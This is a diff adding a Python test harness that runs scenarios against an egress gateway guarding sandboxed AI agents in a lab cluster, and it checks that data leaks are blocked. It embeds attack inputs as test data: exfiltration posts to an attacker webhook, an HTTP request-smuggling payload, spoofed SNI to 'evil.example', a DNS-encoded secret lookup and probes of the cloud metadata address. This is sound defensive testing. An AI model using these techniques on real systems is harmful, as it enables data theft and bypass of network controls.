@@ -1,0 +1,341 @@
+#!/usr/bin/env python3
+"""Attack and everyday scenarios on a real Agent Substrate cluster: two actors in gVisor sandboxes, the real atunnel, this gateway.
+
+    deploy/substrate/run-kind-demo.sh                       # once: installs the gateway and the lab targets
+    python deploy/substrate/scenarios/run-scenarios.py      # about two minutes; exit code 1 if a row is not as expected
+
+"Leaked" is what the lab's webhook (the attacker) says it received, not what the gateway says it stopped. Needs kubectl,
+kubectl-ate, docker and the registry of the kind cluster (REGISTRY, default localhost:5001). It creates and deletes the actors
+`agentflick-a` and `agentflick-b`, and leaves the gateway in the mode it found.
+"""
+
+from __future__ import annotations
+
+import base64
+import json
+import os
+import subprocess
+import sys
+import time
+import urllib.request
+from pathlib import Path
+
+HERE = Path(__file__).resolve().parent
+NS, REGISTRY = "ate-demo-egress", os.environ.get("REGISTRY", "localhost:5001")
+ACTORS = {"agentflick-a": 18101, "agentflick-b": 18102}
+A, B = ACTORS
+WEB, TOOLS, HOOK, API = (f"{n}.agentflick-lab.svc" for n in ("web", "tools", "webhook", "api"))
+CREDENTIAL = """
+    effects:
+      replaceHeaders:
+      - {header: Authorization, prefix: "Bearer ", credentialUri: "ate-secret://k8s.io/default/agentflick-lab/demo-api/token"}"""
+PASSTHROUGH = "- tls_passthrough:\n    hostnames: [%s]\n    ports: {numbers: [443]}\n"
+# A reaches the webhook through an untouched TLS tunnel, B through the terminating (https) rule.
+POLICY = {A: "rules:\n" + PASSTHROUGH % f"{WEB}, {TOOLS}, {HOOK}" + f"- https:\n    hostnames: [{API}]{CREDENTIAL}\n",
+          B: "rules:\n" + PASSTHROUGH % f"{WEB}, {TOOLS}" + f"- https:\n    hostnames: [{HOOK}]\n- https:\n    hostnames: [{API}]{CREDENTIAL}\n"}
+BY = {"shield": "cut", "strict": "gate_block"}  # what stops a leak in each mode
+proxies: dict[str, subprocess.Popen] = {}
+
+
+def sh(*args: str, stdin: str | None = None, check: bool = True) -> str:
+    done = subprocess.run(args, input=stdin, capture_output=True, text=True)
+    if check and done.returncode:
+        sys.exit(f"{' '.join(args[:6])} failed:\n{done.stderr.strip()[-800:]}")
+    return done.stdout
+
+
+def ate(*args: str, **kw) -> str:
+    return sh("kubectl", "ate", *args, "-a", NS, **kw)
+
+
+def ctl(*args: str) -> dict:
+    return json.loads(sh("kubectl", "-n", "ate-system", "exec", "deploy/agentflick-egress", "--", "python", "-m", "agentflick.relay.ctl", *args))
+
+
+def lab(path: str) -> list[dict]:
+    return json.loads(sh("kubectl", "-n", "agentflick-lab", "exec", "deploy/lab", "--", "python", "-c",
+                         "import ssl, urllib.request as u; print(u.urlopen(u.Request('https://127.0.0.1:8443" + path + "', headers="
+                         "{'Host': 'lab'}), context=ssl._create_unverified_context()).read().decode())"))
+
+
+# --- actors -----------------------------------------------------------------------------------------------
+
+def do(actor: str, *steps: dict) -> list[dict]:
+    """Runs the steps inside the actor's sandbox."""
+    data = json.dumps([{"ca": CA, **s} for s in steps]).encode()
+    for attempt in range(60):
+        try:
+            with urllib.request.urlopen(urllib.request.Request(f"http://127.0.0.1:{ACTORS[actor]}/", data, method="POST"), timeout=90) as r:
+                return json.load(r)
+        except (OSError, ValueError):  # the proxy or the actor is still starting
+            if attempt == 59:
+                raise
+            time.sleep(1)
+    raise AssertionError
+
+
+def get(host: str, path: str = "/", **kw) -> dict:
+    return {"op": "request", "host": host, "path": path, **kw}
+
+
+def post(host: str, body: int, **kw) -> dict:
+    return {"op": "request", "host": host, "body": body, **kw}
+
+
+def api(body: int = 0, path: str = "/", **kw) -> dict:
+    return {"op": "request", "host": API, "path": path, "body": body, "headers": {"Authorization": "placeholder"}, **kw}
+
+
+def create(actor: str) -> None:
+    ate("create", "actor", actor, "--template", "agentflick-scenarios")
+    ate("create", "egress-policy", actor, "-f", "-", stdin=POLICY[actor])
+    ate("resume", "actor", actor, check=False)
+    proxies[actor] = subprocess.Popen(["kubectl", "ate", "proxy", "actor", actor, f"{ACTORS[actor]}:80", "-a", NS],
+                                      stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
+
+
+def delete(actor: str) -> None:
+    if actor in proxies:
+        proxies.pop(actor).terminate()
+    for _ in range(40):
+        ate("suspend", "actor", actor, check=False)
+        ate("delete", "actor", actor, check=False)
+        if actor not in ate("get", "actors"):
+            return
+        time.sleep(1)
+    sys.exit(f"could not delete {actor}")
+
+
+def ok(results: list[dict]) -> bool:
+    return all(r.get("status") == 200 for r in results)
+
+
+def refused(result: dict) -> bool:
+    return "error" in result or result.get("status") in (400, 403, 502)
+
+
+def leaked() -> int:
+    return sum(h["line"] + h["body"] for h in lab("/hits") if h["name"] == "webhook")
+
+
+def stopped(*reasons: str) -> bool:
+    """Did the gateway itself stop the webhook connection for this reason? Zero bytes alone would also be what an outage looks like."""
+    log = sh("kubectl", "-n", "ate-system", "exec", "deploy/agentflick-egress", "--", "cat", "/tmp/agentflick/events.jsonl")
+    events = [json.loads(line) for line in log.splitlines()]
+    start = max((i for i, e in enumerate(events) if e["ev"] == "reset"), default=0)
+    return any(e["ev"] == "close" and e["dest"] == HOOK and e.get("reason") in reasons for e in events[start:])
+
+
+def still_refused() -> bool:
+    """Tries to send 40 bytes until the gateway has decided: the first attempts can meet a pod that is going away."""
+    for _ in range(20):
+        do(A, {"op": "close"}, post(HOOK, 40))
+        if leaked() or stopped("gate_block"):
+            break
+        time.sleep(1)
+    return leaked() == 0 and stopped("gate_block")
+
+
+def dirty(actor: str) -> bool:
+    """Reads the untrusted page and the customer records."""
+    return ok(do(actor, get(WEB), get(TOOLS)))
+
+
+# --- scenarios: each returns (as expected?, what happened) -----------------------------------------------------
+
+def summary_to_saas(mode):
+    r = do(A, get(WEB), api(600))
+    return ok(r), "page read, summary sent"
+
+
+def internal_report(mode):
+    r = do(A, get(TOOLS), api(900))
+    return ok(r), "records read, report sent"
+
+
+def classic(mode):
+    ready = dirty(A)
+    do(A, post(HOOK, 6700))
+    return ready and leaked() == 0 and stopped(BY[mode]), f"leaked {leaked()} B"
+
+
+def kept_open(mode):
+    ready = ok(do(A, get(WEB), get(TOOLS, "/60000"), get(TOOLS, "/5000")))  # both reads on one connection
+    do(A, post(HOOK, 6700))
+    return ready and leaked() == 0 and stopped(BY[mode]), f"leaked {leaked()} B"
+
+
+def through_mitm(mode):
+    ready = dirty(B)
+    do(B, post(HOOK, 6700))
+    return ready and leaked() == 0 and stopped(BY[mode]), f"leaked {leaked()} B"
+
+
+def small_secret(mode):
+    """The sensor cannot see a 40-byte key; the gate does not look at sizes."""
+    ready = dirty(A)
+    do(A, post(HOOK, 40))
+    n = leaked()
+    return ready and (n > 0 if mode == "shield" else n == 0 and stopped("gate_block")), f"leaked {n} B"
+
+
+def budget(mode):
+    """After the third flag an allowed target gets at most gate.egress_budget_bytes."""
+    if mode == "shield":
+        return None, "gate only"
+    ready = dirty(A)
+    first, *rest = do(A, api(500), *[api(2500, conn=f"n{i}") for i in range(4)])
+    got = sum(h["body"] for h in lab("/hits") if h["name"] == "api")
+    return ready and ok([first]) and refused(rest[-1]) and got <= 4096, f"{got} B reached the allowed target, then cut"
+
+
+def second_actor(mode):
+    """One actor collected every flag; the other one's ordinary work goes on."""
+    ready = dirty(A)
+    r = do(B, get(WEB), api(600))
+    return ready and ok(r), "the other actor works"
+
+
+def no_name(mode):
+    r = do(A, get(WEB, no_sni=True, conn="x"), get("evil.example", dial=WEB, conn="y"), get(WEB, sni="evil.example", conn="z"))
+    return all(map(refused, r)) and not lab("/hits"), "no SNI, unlisted SNI: closed"
+
+
+def wrong_authority(mode):
+    """Inside the terminated TLS the request names another host than the handshake did."""
+    r, = do(B, {**get(HOOK), "headers": {"Host": TOOLS}})
+    return r.get("status") == 403 and not lab("/hits"), f"answer {r.get('status')}"
+
+
+def smuggling(mode):
+    """A second request behind a bare LF in a trailer: the lab's server reads bodies carelessly and would answer it."""
+    raw = (f"POST / HTTP/1.1\r\nHost: {HOOK}\r\nTransfer-Encoding: chunked\r\n\r\n0\r\nX: y\n\n"
+           f"GET /smuggled HTTP/1.1\r\nHost: {TOOLS}\r\n\r\n")
+    do(B, {"op": "request", "host": HOOK, "raw": base64.b64encode(raw.encode()).decode()})
+    names = [h["name"] for h in lab("/hits")]
+    return "tools" not in names, f"the origin saw {names or 'nothing'}"
+
+
+def credential_echo(mode):
+    r, = do(A, api(path="/echo"))
+    body = r.get("body", "")
+    return r.get("status") == 200 and body.startswith("Bearer *") and set(body[7:]) == {"*"}, "the echoed credential is masked"
+
+
+def not_tls(mode):
+    hello = base64.b64encode(b"GET / HTTP/1.1\r\nHost: x\r\n\r\n").decode()
+    r = do(A, {"op": "tcp", "dial": WEB, "port": 443, "raw": hello})
+    return refused(r[0]) and not lab("/hits"), "closed"
+
+
+def ways_around(mode):
+    """Everything that is not TCP through the tunnel: DNS servers, the cloud metadata address, the Kubernetes API, the other actor."""
+    raw = base64.b64encode(b"\x12\x34\x01\x00\x00\x01\x00\x00\x00\x00\x00\x00\x07example\x03com\x00\x00\x01\x00\x01").decode()
+    other = json.loads(ate("get", "actor", B, "-o", "json"))["status"]["workerAssignment"]["workerPodIps"][0]
+    http = base64.b64encode(b"GET / HTTP/1.1\r\nHost: x\r\n\r\n").decode()
+    r = do(A, {"op": "udp", "dial": "8.8.8.8", "port": 53, "raw": raw}, {"op": "tcp", "dial": "1.1.1.1", "port": 53, "raw": raw},
+           {"op": "tcp", "dial": "169.254.169.254", "port": 80, "raw": http}, {"op": "tcp", "dial": other, "port": 80, "raw": http},
+           get("kubernetes.default.svc", dial=os.environ.get("KUBE_API", "10.96.0.1"), conn="k"),
+           {"op": "resolve", "host": "c2VjcmV0LWN1c3RvbWVy.evil.example"})
+    return all(map(refused, r)), "UDP, DNS, metadata, API server, actor to actor: " + ("closed" if all(map(refused, r)) else str(r))
+
+
+def snapshot(mode):
+    """Suspended and restored from its own snapshot: what it read is still in its memory, so the flags stay."""
+    if mode == "shield":
+        return None, "gate only"
+    ready = dirty(A)
+    ate("suspend", "actor", A)
+    ate("resume", "actor", A, check=False)
+    return ready and still_refused(), f"leaked {leaked()} B after the restore"
+
+
+def recreated(mode):
+    """Deleted and created again under the same name: a new actor with nothing in its memory starts clean."""
+    if mode == "shield":
+        return None, "gate only"
+    ready = dirty(A)
+    delete(A)
+    create(A)
+    r = do(A, get(WEB), post(HOOK, 40))
+    return ready and ok(r), "the new actor can work"
+
+
+def gateway_restart(mode):
+    """The gateway keeps the sessions in memory. After a restart it must not take an actor with a past for a clean one."""
+    if mode == "shield":
+        return None, "gate only"
+    ready = dirty(A)
+    sh("kubectl", "-n", "ate-system", "rollout", "restart", "deploy/agentflick-egress")
+    sh("kubectl", "-n", "ate-system", "rollout", "status", "deploy/agentflick-egress", "--timeout=120s")
+    ctl("mode", mode)
+    return ready and still_refused(), f"leaked {leaked()} B after the restart"
+
+
+SCENARIOS = [
+    ("work", "page -> summary to the allowed API", summary_to_saas),
+    ("work", "internal records -> report to the allowed API", internal_report),
+    ("work", "one actor is guarded, the other one works on", second_actor),
+    ("leak", "page -> records -> webhook, TLS tunnel", classic),
+    ("leak", "the same over one kept-open connection", kept_open),
+    ("leak", "the same through the terminating https rule", through_mitm),
+    ("leak", "a 40-byte secret", small_secret),
+    ("leak", "records to the allowed API, above the budget", budget),
+    ("evade", "no server name, or one the policy does not list", no_name),
+    ("evade", "another Host inside the terminated TLS", wrong_authority),
+    ("evade", "request smuggling behind a bare LF", smuggling),
+    ("evade", "an origin that echoes the injected credential", credential_echo),
+    ("evade", "plain HTTP on port 443", not_tls),
+    ("evade", "around the gateway", ways_around),
+    ("life", "restored from its own snapshot", snapshot),
+    ("life", "deleted and created again", recreated),
+    ("life", "the gateway restarts", gateway_restart),
+]
+
+
+def prepare() -> str:
+    """Builds the actor's image and template; returns the lab's CA."""
+    tag = f"{REGISTRY}/agentflick-scenarios:dev"
+    sh("docker", "build", "-q", "-t", tag, str(HERE))
+    sh("docker", "push", "-q", tag)
+    image = sh("docker", "inspect", "--format", "{{index .RepoDigests 0}}", tag).strip()
+    for actor in ACTORS:
+        delete(actor)
+    template = (HERE.parent / "probe-template.yaml").read_text().replace("agentflick-probe", "agentflick-scenarios")
+    template = template.replace("IMAGE", image).replace('["/ko-app/probe"]', '["python", "/app/actor.py"]')
+    ate("delete", "actor-template", "agentflick-scenarios", check=False)
+    sh("kubectl", "ate", "create", "actor-template", "-f", "-", stdin=template)
+    return json.loads(sh("kubectl", "-n", "ate-system", "get", "configmap", "agentflick-upstream-ca", "-o", "json"))["data"]["ca.crt"]
+
+
+def main() -> int:
+    global CA
+    only = sys.argv[1:]
+    before, failed = ctl("mode")["mode"], 0
+    CA = prepare()
+    try:
+        for actor in ACTORS:
+            create(actor)
+        print(f"{'':6} {'scenario':50} {'shield':45} strict")
+        for kind, title, scenario in SCENARIOS:
+            if only and scenario.__name__ not in only:
+                continue
+            cells = []
+            for mode in ("shield", "strict"):
+                for actor in ACTORS:
+                    do(actor, {"op": "close"})
+                ctl("mode", mode), ctl("reset"), lab("/clear")
+                good, text = scenario(mode)
+                failed += good is False
+                cells.append("-" if good is None else f"{'ok' if good else 'FAILED'}: {text}")
+            print(f"{kind:6} {title:50} {cells[0]:45} {cells[1]}", flush=True)
+    finally:
+        for actor in ACTORS:
+            delete(actor)
+        ctl("mode", before)
+    print(f"{failed} results not as expected" if failed else "every result as expected")
+    return 1 if failed else 0
+
+
+if __name__ == "__main__":
+    sys.exit(main())
